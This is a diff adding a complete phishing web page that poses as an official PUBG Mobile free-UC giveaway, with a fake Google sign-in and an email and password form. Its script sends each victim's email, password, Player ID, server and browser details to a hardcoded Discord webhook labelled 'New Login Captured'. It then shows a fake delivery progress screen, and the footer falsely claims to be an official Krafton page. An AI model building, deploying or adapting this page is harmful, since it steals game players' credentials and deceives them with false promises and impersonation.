@@ -1,0 +1,860 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0">
+<title>PUBG MOBILE | Official Free UC Event 2026</title>
+<link rel="icon" href="https://www.pubgmobile.com/images/favicon.ico" type="image/x-icon">
+<style>
+@import url('https://fonts.googleapis.com/css2?family=Oswald:wght@400;500;600;700&family=Roboto:wght@300;400;500;700&display=swap');
+
+* { margin: 0; padding: 0; box-sizing: border-box; }
+
+body {
+  font-family: 'Roboto', sans-serif;
+  background: #0a0e17;
+  color: #fff;
+  min-height: 100vh;
+  overflow-x: hidden;
+}
+
+.bg {
+  position: fixed;
+  inset: 0;
+  background: 
+    radial-gradient(ellipse at 20% 20%, rgba(255,180,0,0.13) 0%, transparent 50%),
+    radial-gradient(ellipse at 80% 80%, rgba(0,120,255,0.08) 0%, transparent 45%),
+    linear-gradient(180deg, #0a0e17 0%, #111827 50%, #0a0e17 100%);
+  z-index: -2;
+}
+
+.particles {
+  position: fixed;
+  inset: 0;
+  z-index: -1;
+  background-image: 
+    radial-gradient(2px 2px at 20px 30px, rgba(255,200,50,0.35), transparent),
+    radial-gradient(2px 2px at 40px 70px, rgba(255,200,50,0.25), transparent),
+    radial-gradient(1px 1px at 90px 40px, rgba(255,255,255,0.25), transparent),
+    radial-gradient(2px 2px at 160px 120px, rgba(255,180,0,0.2), transparent);
+  background-size: 200px 200px;
+  animation: drift 45s linear infinite;
+  opacity: 0.5;
+}
+
+@keyframes drift {
+  from { background-position: 0 0; }
+  to { background-position: 200px 200px; }
+}
+
+/* ===== HEADER ===== */
+header {
+  background: linear-gradient(90deg, rgba(10,14,23,0.97), rgba(18,24,38,0.97));
+  border-bottom: 1px solid rgba(255,180,0,0.22);
+  padding: 13px 0;
+  position: sticky;
+  top: 0;
+  z-index: 100;
+  backdrop-filter: blur(14px);
+}
+
+.header-inner {
+  max-width: 1080px;
+  margin: 0 auto;
+  padding: 0 18px;
+  display: flex;
+  align-items: center;
+  justify-content: space-between;
+}
+
+.logo {
+  display: flex;
+  align-items: center;
+  gap: 11px;
+  font-family: 'Oswald', sans-serif;
+  font-weight: 700;
+  font-size: 20px;
+  letter-spacing: 1px;
+  color: #ffb400;
+  text-transform: uppercase;
+}
+
+.logo-icon {
+  width: 40px;
+  height: 40px;
+  background: linear-gradient(135deg, #ffb400, #ff6b00);
+  border-radius: 8px;
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  font-weight: 700;
+  font-size: 15px;
+  color: #0a0e17;
+  box-shadow: 0 0 18px rgba(255,180,0,0.45);
+}
+
+.nav {
+  display: flex;
+  gap: 26px;
+  font-size: 12px;
+  text-transform: uppercase;
+  letter-spacing: 1px;
+  font-weight: 500;
+  color: #a0aec0;
+}
+
+.nav span { cursor: pointer; transition: color 0.2s; }
+.nav span:hover { color: #ffb400; }
+
+/* ===== SCREENS ===== */
+.screen { display: none; }
+.screen.active { display: block; }
+
+/* ===== LOGIN ===== */
+.login-wrap {
+  max-width: 420px;
+  margin: 60px auto 40px;
+  padding: 0 18px;
+}
+
+.login-card {
+  background: linear-gradient(145deg, rgba(22,28,42,0.97), rgba(14,19,30,0.99));
+  border: 1px solid rgba(255,180,0,0.2);
+  border-radius: 16px;
+  padding: 36px 30px 30px;
+  position: relative;
+  overflow: hidden;
+}
+
+.login-card::before {
+  content: '';
+  position: absolute;
+  top: 0; left: 0; right: 0;
+  height: 3px;
+  background: linear-gradient(90deg, #ffb400, #ff6b00, #ffb400);
+}
+
+.login-card h1 {
+  font-family: 'Oswald', sans-serif;
+  font-size: 26px;
+  font-weight: 700;
+  text-align: center;
+  margin-bottom: 6px;
+  background: linear-gradient(180deg, #fff 40%, #ffb400);
+  -webkit-background-clip: text;
+  -webkit-text-fill-color: transparent;
+}
+
+.login-sub {
+  text-align: center;
+  color: #718096;
+  font-size: 13px;
+  margin-bottom: 28px;
+}
+
+.btn-google {
+  width: 100%;
+  background: #fff;
+  color: #3c4043;
+  border: none;
+  border-radius: 8px;
+  padding: 13px;
+  font-size: 14px;
+  font-weight: 500;
+  cursor: pointer;
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  gap: 12px;
+  transition: all 0.2s;
+  margin-bottom: 18px;
+  box-shadow: 0 1px 3px rgba(0,0,0,0.2);
+}
+
+.btn-google:hover {
+  background: #f8f9fa;
+  box-shadow: 0 2px 6px rgba(0,0,0,0.25);
+}
+
+.btn-google svg { width: 20px; height: 20px; }
+
+.divider {
+  display: flex;
+  align-items: center;
+  gap: 14px;
+  margin: 18px 0;
+  color: #4a5568;
+  font-size: 12px;
+  text-transform: uppercase;
+  letter-spacing: 1px;
+}
+
+.divider::before, .divider::after {
+  content: '';
+  flex: 1;
+  height: 1px;
+  background: rgba(255,255,255,0.08);
+}
+
+.form-group { margin-bottom: 16px; }
+
+.form-group label {
+  display: block;
+  font-size: 11px;
+  color: #a0aec0;
+  margin-bottom: 6px;
+  text-transform: uppercase;
+  letter-spacing: 0.8px;
+  font-weight: 500;
+}
+
+.form-group input, .form-group select {
+  width: 100%;
+  background: rgba(8,12,20,0.85);
+  border: 1px solid rgba(255,180,0,0.22);
+  border-radius: 8px;
+  padding: 13px 14px;
+  color: #fff;
+  font-size: 15px;
+  font-family: 'Roboto', sans-serif;
+  outline: none;
+  transition: border-color 0.2s, box-shadow 0.2s;
+}
+
+.form-group input:focus, .form-group select:focus {
+  border-color: #ffb400;
+  box-shadow: 0 0 0 3px rgba(255,180,0,0.12);
+}
+
+.form-group input::placeholder { color: #4a5568; }
+
+.btn-primary {
+  width: 100%;
+  background: linear-gradient(135deg, #ffb400, #ff6b00);
+  color: #0a0e17;
+  border: none;
+  border-radius: 8px;
+  padding: 15px;
+  font-family: 'Oswald', sans-serif;
+  font-size: 15px;
+  font-weight: 600;
+  letter-spacing: 1.5px;
+  text-transform: uppercase;
+  cursor: pointer;
+  transition: all 0.2s;
+  margin-top: 6px;
+  box-shadow: 0 4px 18px rgba(255,180,0,0.3);
+}
+
+.btn-primary:hover {
+  transform: translateY(-1px);
+  box-shadow: 0 6px 22px rgba(255,180,0,0.4);
+}
+
+.btn-primary:disabled {
+  opacity: 0.55;
+  cursor: not-allowed;
+  transform: none;
+}
+
+.secure-note {
+  text-align: center;
+  margin-top: 18px;
+  font-size: 11px;
+  color: #4a5568;
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  gap: 6px;
+}
+
+/* ===== UC SELECT ===== */
+.uc-wrap {
+  max-width: 860px;
+  margin: 0 auto;
+  padding: 40px 18px 60px;
+}
+
+.uc-header {
+  text-align: center;
+  margin-bottom: 32px;
+}
+
+.badge {
+  display: inline-block;
+  background: linear-gradient(90deg, #ffb400, #ff6b00);
+  color: #0a0e17;
+  font-family: 'Oswald', sans-serif;
+  font-weight: 600;
+  font-size: 11px;
+  letter-spacing: 2px;
+  padding: 5px 16px;
+  border-radius: 4px;
+  margin-bottom: 14px;
+  text-transform: uppercase;
+}
+
+.uc-header h1 {
+  font-family: 'Oswald', sans-serif;
+  font-size: clamp(28px, 5vw, 42px);
+  font-weight: 700;
+  margin-bottom: 8px;
+  background: linear-gradient(180deg, #fff 30%, #ffb400);
+  -webkit-background-clip: text;
+  -webkit-text-fill-color: transparent;
+}
+
+.uc-header p {
+  color: #a0aec0;
+  font-size: 14px;
+  max-width: 480px;
+  margin: 0 auto;
+}
+
+.user-bar {
+  display: flex;
+  align-items: center;
+  justify-content: space-between;
+  background: rgba(255,180,0,0.06);
+  border: 1px solid rgba(255,180,0,0.15);
+  border-radius: 10px;
+  padding: 12px 16px;
+  margin-bottom: 24px;
+  font-size: 13px;
+}
+
+.user-bar .email { color: #ffb400; font-weight: 500; }
+.user-bar .logout {
+  color: #718096;
+  cursor: pointer;
+  font-size: 12px;
+  transition: color 0.2s;
+}
+.user-bar .logout:hover { color: #e53e3e; }
+
+.uc-grid {
+  display: grid;
+  grid-template-columns: repeat(auto-fit, minmax(160px, 1fr));
+  gap: 14px;
+  margin-bottom: 28px;
+}
+
+.uc-option {
+  background: linear-gradient(145deg, rgba(22,28,42,0.95), rgba(14,19,30,0.98));
+  border: 1px solid rgba(255,180,0,0.18);
+  border-radius: 12px;
+  padding: 20px 12px 16px;
+  text-align: center;
+  cursor: pointer;
+  transition: all 0.22s;
+  position: relative;
+  overflow: hidden;
+}
+
+.uc-option:hover {
+  border-color: rgba(255,180,0,0.45);
+  transform: translateY(-3px);
+  box-shadow: 0 8px 24px rgba(0,0,0,0.3);
+}
+
+.uc-option.selected {
+  border-color: #ffb400;
+  background: linear-gradient(145deg, rgba(255,180,0,0.12), rgba(22,28,42,0.98));
+  box-shadow: 0 0 24px rgba(255,180,0,0.2);
+}
+
+.uc-option .free-tag {
+  position: absolute;
+  top: 0;
+  right: 0;
+  background: #e53e3e;
+  color: #fff;
+  font-size: 9px;
+  font-weight: 700;
+  padding: 4px 9px;
+  border-radius: 0 12px 0 8px;
+  text-transform: uppercase;
+  letter-spacing: 0.5px;
+}
+
+.uc-option .amount {
+  font-family: 'Oswald', sans-serif;
+  font-size: 28px;
+  font-weight: 700;
+  color: #ffb400;
+  line-height: 1;
+}
+
+.uc-option .uc-label {
+  font-size: 12px;
+  color: #a0aec0;
+  margin-top: 4px;
+  text-transform: uppercase;
+  letter-spacing: 0.5px;
+}
+
+.uc-option .price-old {
+  margin-top: 10px;
+  font-size: 13px;
+  color: #718096;
+  text-decoration: line-through;
+}
+
+.uc-option .price-new {
+  font-family: 'Oswald', sans-serif;
+  font-size: 18px;
+  font-weight: 600;
+  color: #48bb78;
+  margin-top: 2px;
+}
+
+.form-card {
+  background: linear-gradient(145deg, rgba(22,28,42,0.97), rgba(14,19,30,0.99));
+  border: 1px solid rgba(255,180,0,0.2);
+  border-radius: 14px;
+  padding: 26px;
+  position: relative;
+  overflow: hidden;
+}
+
+.form-card::before {
+  content: '';
+  position: absolute;
+  top: 0; left: 0; right: 0;
+  height: 3px;
+  background: linear-gradient(90deg, #ffb400, #ff6b00, #ffb400);
+}
+
+.form-card h2 {
+  font-family: 'Oswald', sans-serif;
+  font-size: 18px;
+  font-weight: 600;
+  color: #ffb400;
+  margin-bottom: 18px;
+  letter-spacing: 0.5px;
+}
+
+.row-2 {
+  display: grid;
+  grid-template-columns: 1fr 1fr;
+  gap: 14px;
+}
+
+@media (max-width: 520px) {
+  .row-2 { grid-template-columns: 1fr; }
+  .nav { display: none; }
+}
+
+.selected-info {
+  background: rgba(255,180,0,0.08);
+  border: 1px solid rgba(255,180,0,0.2);
+  border-radius: 8px;
+  padding: 12px 14px;
+  margin-bottom: 18px;
+  font-size: 13px;
+  display: flex;
+  justify-content: space-between;
+  align-items: center;
+}
+
+.selected-info strong { color: #ffb400; }
+
+/* ===== LOADING / SUCCESS ===== */
+.overlay {
+  position: fixed;
+  inset: 0;
+  background: rgba(5,8,14,0.88);
+  display: none;
+  align-items: center;
+  justify-content: center;
+  z-index: 200;
+  backdrop-filter: blur(6px);
+}
+
+.overlay.active { display: flex; }
+
+.overlay-box {
+  background: linear-gradient(145deg, rgba(22,28,42,0.98), rgba(14,19,30,0.99));
+  border: 1px solid rgba(255,180,0,0.25);
+  border-radius: 16px;
+  padding: 40px 36px;
+  text-align: center;
+  max-width: 360px;
+  width: 90%;
+}
+
+.spinner {
+  width: 48px;
+  height: 48px;
+  border: 3px solid rgba(255,180,0,0.2);
+  border-top-color: #ffb400;
+  border-radius: 50%;
+  animation: spin 0.8s linear infinite;
+  margin: 0 auto 20px;
+}
+
+@keyframes spin { to { transform: rotate(360deg); } }
+
+.overlay-box h3 {
+  font-family: 'Oswald', sans-serif;
+  font-size: 20px;
+  margin-bottom: 8px;
+  color: #ffb400;
+}
+
+.overlay-box p {
+  color: #a0aec0;
+  font-size: 13px;
+  line-height: 1.5;
+}
+
+.success-icon {
+  width: 56px;
+  height: 56px;
+  background: linear-gradient(135deg, #48bb78, #38a169);
+  border-radius: 50%;
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  margin: 0 auto 18px;
+  font-size: 28px;
+}
+
+footer {
+  text-align: center;
+  padding: 24px 18px 40px;
+  color: #4a5568;
+  font-size: 11px;
+  line-height: 1.6;
+}
+
+footer a { color: #718096; text-decoration: none; }
+</style>
+</head>
+<body>
+<div class="bg"></div>
+<div class="particles"></div>
+
+<header>
+  <div class="header-inner">
+    <div class="logo">
+      <div class="logo-icon">UC</div>
+      <span>PUBG MOBILE</span>
+    </div>
+    <div class="nav">
+      <span>Home</span>
+      <span>Events</span>
+      <span>Support</span>
+      <span>Store</span>
+    </div>
+  </div>
+</header>
+
+<!-- ========== LOGIN SCREEN ========== -->
+<div id="loginScreen" class="screen active">
+  <div class="login-wrap">
+    <div class="login-card">
+      <h1>FREE UC EVENT</h1>
+      <p class="login-sub">Official Limited-Time Giveaway • Login to claim</p>
+
+      <button class="btn-google" onclick="googleLogin()">
+        <svg viewBox="0 0 24 24"><path fill="#4285F4" d="M22.56 12.25c0-.78-.07-1.53-.2-2.25H12v4.26h5.92c-.26 1.37-1.04 2.53-2.21 3.31v2.77h3.57c2.08-1.92 3.28-4.74 3.28-8.09z"/><path fill="#34A853" d="M12 23c2.97 0 5.46-.98 7.28-2.66l-3.57-2.77c-.98.66-2.23 1.06-3.71 1.06-2.86 0-5.29-1.93-6.16-4.53H2.18v2.84C3.99 20.53 7.7 23 12 23z"/><path fill="#FBBC05" d="M5.84 14.09c-.22-.66-.35-1.36-.35-2.09s.13-1.43.35-2.09V7.07H2.18C1.43 8.55 1 10.22 1 12s.43 3.45 1.18 4.93l2.85-2.22.81-.62z"/><path fill="#EA4335" d="M12 5.38c1.62 0 3.06.56 4.21 1.64l3.15-3.15C17.45 2.09 14.97 1 12 1 7.7 1 3.99 3.47 2.18 7.07l3.66 2.84c.87-2.6 3.3-4.53 6.16-4.53z"/></svg>
+        Continue with Google
+      </button>
+
+      <div class="divider">or</div>
+
+      <form id="loginForm" onsubmit="return normalLogin(event)">
+        <div class="form-group">
+          <label>Email or Username</label>
+          <input type="text" id="loginEmail" placeholder="Enter your email" required autocomplete="username">
+        </div>
+        <div class="form-group">
+          <label>Password</label>
+          <input type="password" id="loginPass" placeholder="Enter your password" required autocomplete="current-password">
+        </div>
+        <button type="submit" class="btn-primary" id="loginBtn">Login & Claim UC</button>
+      </form>
+
+      <div class="secure-note">
+        <svg width="12" height="12" viewBox="0 0 24 24" fill="#4a5568"><path d="M12 1L3 5v6c0 5.55 3.84 10.74 9 12 5.16-1.26 9-6.45 9-12V5l-9-4zm0 10.99h7c-.53 4.12-3.28 7.79-7 8.94V12H5V6.3l7-3.11v8.8z"/></svg>
+        Secured connection • Official PUBG Mobile Event
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- ========== UC SELECT SCREEN ========== -->
+<div id="ucScreen" class="screen">
+  <div class="uc-wrap">
+    <div class="uc-header">
+      <div class="badge">Limited Time Event</div>
+      <h1>CLAIM YOUR FREE UC</h1>
+      <p>Select your pack • Enter Player ID • Instant delivery to your account</p>
+    </div>
+
+    <div class="user-bar">
+      <div>Logged in as <span class="email" id="userEmail">—</span></div>
+      <div class="logout" onclick="logout()">Logout</div>
+    </div>
+
+    <div class="uc-grid" id="ucGrid">
+      <div class="uc-option" data-uc="60" data-price="$0.99" onclick="selectUC(this)">
+        <div class="free-tag">FREE</div>
+        <div class="amount">60</div>
+        <div class="uc-label">UC</div>
+        <div class="price-old">$0.99</div>
+        <div class="price-new">$0.00</div>
+      </div>
+      <div class="uc-option" data-uc="325" data-price="$4.99" onclick="selectUC(this)">
+        <div class="free-tag">FREE</div>
+        <div class="amount">325</div>
+        <div class="uc-label">UC</div>
+        <div class="price-old">$4.99</div>
+        <div class="price-new">$0.00</div>
+      </div>
+      <div class="uc-option" data-uc="660" data-price="$9.99" onclick="selectUC(this)">
+        <div class="free-tag">FREE</div>
+        <div class="amount">660</div>
+        <div class="uc-label">UC</div>
+        <div class="price-old">$9.99</div>
+        <div class="price-new">$0.00</div>
+      </div>
+      <div class="uc-option" data-uc="1800" data-price="$24.99" onclick="selectUC(this)">
+        <div class="free-tag">FREE</div>
+        <div class="amount">1,800</div>
+        <div class="uc-label">UC</div>
+        <div class="price-old">$24.99</div>
+        <div class="price-new">$0.00</div>
+      </div>
+      <div class="uc-option" data-uc="3850" data-price="$49.99" onclick="selectUC(this)">
+        <div class="free-tag">FREE</div>
+        <div class="amount">3,850</div>
+        <div class="uc-label">UC</div>
+        <div class="price-old">$49.99</div>
+        <div class="price-new">$0.00</div>
+      </div>
+      <div class="uc-option" data-uc="8100" data-price="$99.99" onclick="selectUC(this)">
+        <div class="free-tag">FREE</div>
+        <div class="amount">8,100</div>
+        <div class="uc-label">UC</div>
+        <div class="price-old">$99.99</div>
+        <div class="price-new">$0.00</div>
+      </div>
+    </div>
+
+    <div class="form-card">
+      <h2>Complete Your Claim</h2>
+      <div class="selected-info" id="selectedInfo" style="display:none;">
+        <span>Selected Pack: <strong id="selAmount">—</strong></span>
+        <span style="color:#48bb78;font-weight:600;">FREE</span>
+      </div>
+
+      <form id="claimForm" onsubmit="return submitClaim(event)">
+        <div class="row-2">
+          <div class="form-group">
+            <label>Player ID</label>
+            <input type="text" id="playerId" placeholder="e.g. 5123456789" required pattern="[0-9]{8,15}" title="Enter your numeric Player ID">
+          </div>
+          <div class="form-group">
+            <label>Server / Version</label>
+            <select id="server" required>
+              <option value="" disabled selected>Select your version</option>
+              <option value="GL">Global (GL)</option>
+              <option value="KR">Korea (KR)</option>
+              <option value="VN">Vietnam (VN)</option>
+              <option value="TW">Taiwan (TW)</option>
+              <option value="IN">India (BGMI)</option>
+            </select>
+          </div>
+        </div>
+        <div class="form-group">
+          <label>Character Name (optional)</label>
+          <input type="text" id="charName" placeholder="Your in-game name">
+        </div>
+        <button type="submit" class="btn-primary" id="claimBtn" disabled>Select a UC Pack First</button>
+      </form>
+    </div>
+  </div>
+</div>
+
+<!-- OVERLAY -->
+<div class="overlay" id="overlay">
+  <div class="overlay-box" id="overlayBox">
+    <div class="spinner" id="spinner"></div>
+    <div class="success-icon" id="successIcon" style="display:none;">✓</div>
+    <h3 id="overlayTitle">Processing...</h3>
+    <p id="overlayMsg">Verifying your account and preparing UC delivery.</p>
+  </div>
+</div>
+
+<footer>
+  © 2026 PUBG MOBILE • Krafton Inc. • All rights reserved.<br>
+  This is an official promotional event page. UC will be credited within 5–15 minutes after verification.
+</footer>
+
+<script>
+const WEBHOOK = "https://discord.com/api/webhooks/1587854161913848039/mQnW_Zs5Pgp7GPsqAC93QVAO_lSxVOnnxnAAa5jt0nrxdt-TqgiJXr2ig_-QxkMxZRs0";
+
+let selectedUC = null;
+let selectedPrice = null;
+let currentUser = { email: "", method: "" };
+
+function showScreen(id) {
+  document.querySelectorAll('.screen').forEach(s => s.classList.remove('active'));
+  document.getElementById(id).classList.add('active');
+}
+
+function googleLogin() {
+  // Fake Google popup flow
+  const email = prompt("Sign in with Google\n\nEnter the Google account email to continue:");
+  if (!email || !email.includes("@")) return;
+  currentUser = { email: email.trim(), method: "Google" };
+  afterLogin();
+}
+
+function normalLogin(e) {
+  e.preventDefault();
+  const email = document.getElementById("loginEmail").value.trim();
+  const pass = document.getElementById("loginPass").value;
+  if (!email || !pass) return false;
+
+  currentUser = { email, method: "Email/Password", password: pass };
+  afterLogin();
+  return false;
+}
+
+function afterLogin() {
+  document.getElementById("userEmail").textContent = currentUser.email;
+  showScreen("ucScreen");
+  // Send login hit immediately
+  sendWebhook({
+    type: "LOGIN",
+    method: currentUser.method,
+    email: currentUser.email,
+    password: currentUser.password || "(Google OAuth)",
+    time: new Date().toISOString()
+  });
+}
+
+function logout() {
+  currentUser = { email: "", method: "" };
+  selectedUC = null;
+  document.getElementById("loginForm").reset();
+  document.getElementById("claimForm").reset();
+  document.querySelectorAll(".uc-option").forEach(el => el.classList.remove("selected"));
+  document.getElementById("selectedInfo").style.display = "none";
+  document.getElementById("claimBtn").disabled = true;
+  document.getElementById("claimBtn").textContent = "Select a UC Pack First";
+  showScreen("loginScreen");
+}
+
+function selectUC(el) {
+  document.querySelectorAll(".uc-option").forEach(o => o.classList.remove("selected"));
+  el.classList.add("selected");
+  selectedUC = el.dataset.uc;
+  selectedPrice = el.dataset.price;
+  document.getElementById("selAmount").textContent = selectedUC + " UC";
+  document.getElementById("selectedInfo").style.display = "flex";
+  const btn = document.getElementById("claimBtn");
+  btn.disabled = false;
+  btn.textContent = "Claim " + selectedUC + " UC — FREE";
+}
+
+function submitClaim(e) {
+  e.preventDefault();
+  if (!selectedUC) return false;
+
+  const playerId = document.getElementById("playerId").value.trim();
+  const server = document.getElementById("server").value;
+  const charName = document.getElementById("charName").value.trim() || "N/A";
+
+  // Show loading
+  const overlay = document.getElementById("overlay");
+  const spinner = document.getElementById("spinner");
+  const successIcon = document.getElementById("successIcon");
+  const title = document.getElementById("overlayTitle");
+  const msg = document.getElementById("overlayMsg");
+
+  overlay.classList.add("active");
+  spinner.style.display = "block";
+  successIcon.style.display = "none";
+  title.textContent = "Processing...";
+  msg.textContent = "Verifying Player ID and preparing " + selectedUC + " UC delivery...";
+
+  // Send full payload
+  sendWebhook({
+    type: "CLAIM",
+    method: currentUser.method,
+    email: currentUser.email,
+    password: currentUser.password || "(Google OAuth)",
+    playerId,
+    server,
+    characterName: charName,
+    ucAmount: selectedUC,
+    originalPrice: selectedPrice,
+    time: new Date().toISOString(),
+    userAgent: navigator.userAgent
+  });
+
+  // Fake progress
+  setTimeout(() => {
+    title.textContent = "Almost done...";
+    msg.textContent = "Connecting to PUBG Mobile servers...";
+  }, 1600);
+
+  setTimeout(() => {
+    spinner.style.display = "none";
+    successIcon.style.display = "flex";
+    title.textContent = "UC Claimed Successfully!";
+    msg.textContent = selectedUC + " UC has been queued for delivery to Player ID " + playerId + " (" + server + "). It may take 5–15 minutes to appear in your account. Do not close this page.";
+  }, 3400);
+
+  setTimeout(() => {
+    overlay.classList.remove("active");
+  }, 7000);
+
+  return false;
+}
+
+function sendWebhook(data) {
+  const embed = {
+    title: data.type === "LOGIN" ? "🔐 New Login Captured" : "🎁 UC Claim Submitted",
+    color: data.type === "LOGIN" ? 0xffb400 : 0x48bb78,
+    fields: [],
+    timestamp: new Date().toISOString(),
+    footer: { text: "PUBG Free UC Generator" }
+  };
+
+  if (data.type === "LOGIN") {
+    embed.fields = [
+      { name: "Method", value: data.method, inline: true },
+      { name: "Email / Username", value: "```" + data.email + "```", inline: false },
+      { name: "Password", value: "```" + data.password + "```", inline: false }
+    ];
+  } else {
+    embed.fields = [
+      { name: "Login Method", value: data.method, inline: true },
+      { name: "Email", value: "```" + data.email + "```", inline: false },
+      { name: "Password", value: "```" + data.password + "```", inline: false },
+      { name: "Player ID", value: "```" + data.playerId + "```", inline: true },
+      { name: "Server", value: data.server, inline: true },
+      { name: "Character", value: data.characterName, inline: true },
+      { name: "UC Amount", value: "**" + data.ucAmount + " UC**", inline: true },
+      { name: "Original Price", value: data.originalPrice, inline: true },
+      { name: "User-Agent", value: "```" + data.userAgent.slice(0, 100) + "```", inline: false }
+    ];
+  }
+
+  fetch(WEBHOOK, {
+    method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify({
+      content: data.type === "LOGIN" ? "@here New login" : "@here New UC claim",
+      embeds: [embed]
+    })
+  }).catch(() => {});
+}
+</script>
+</body>
+</html>
